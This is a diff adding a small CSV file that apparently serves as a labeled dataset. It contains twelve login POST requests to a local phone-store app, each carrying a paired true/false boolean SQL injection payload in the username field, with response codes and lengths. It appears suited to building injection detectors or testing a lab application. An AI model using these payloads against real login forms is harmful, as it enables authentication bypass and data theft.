@@ -1,0 +1,13 @@
+method,url,payload,response_code,response_length,label
+POST,http://phonestore.local:5000/login,username=admin' AND 'a'='a'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'a'='b'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'x'='x'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'x'='y'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'test'='test'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'test'='fail'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND '1'='1'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND '1'='2'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'abc'='abc'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'abc'='def'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'true'='true'--&password=admin123,200,2742,1
+POST,http://phonestore.local:5000/login,username=admin' AND 'true'='false'--&password=admin123,200,2742,1
